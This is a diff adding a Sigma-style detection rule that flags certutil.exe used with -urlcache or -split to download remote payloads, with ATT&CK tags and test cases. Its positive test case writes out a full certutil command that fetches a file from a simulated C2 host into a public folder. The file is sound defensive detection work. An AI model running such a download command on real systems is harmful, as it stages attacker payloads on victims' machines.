@@ -1,0 +1,28 @@
+title: Living-off-the-Land Payload Download via Certutil
+id: sx-005-certutil-ingress
+status: stable
+level: high
+author: SentinelX Detection Engineering
+description: Detects abuse of Windows certutil.exe with -urlcache or -split flags to download remote payloads from external infrastructure.
+logsource:
+  product: sysmon
+  category: process
+detection:
+  selection:
+    process_name|endswith: certutil.exe
+    command_line|contains:
+      - -urlcache
+      - -split
+  condition: selection
+tags:
+  - attack.command-and-control
+  - attack.defense-evasion
+  - attack.t1105
+  - attack.t1140
+falsepositives:
+  - Rare administrative PKI certificate revocation list troubleshooting.
+test_cases:
+  positive:
+    - {source_type: sysmon, event_category: process, process_name: certutil.exe, command_line: "certutil.exe -urlcache -split -f http://c2-sync.malicious-sim.example/stage/update.bin C:\\Users\\Public\\update.bin"}
+  negative:
+    - {source_type: sysmon, event_category: process, process_name: certutil.exe, command_line: "certutil.exe -verify cert.cer"}
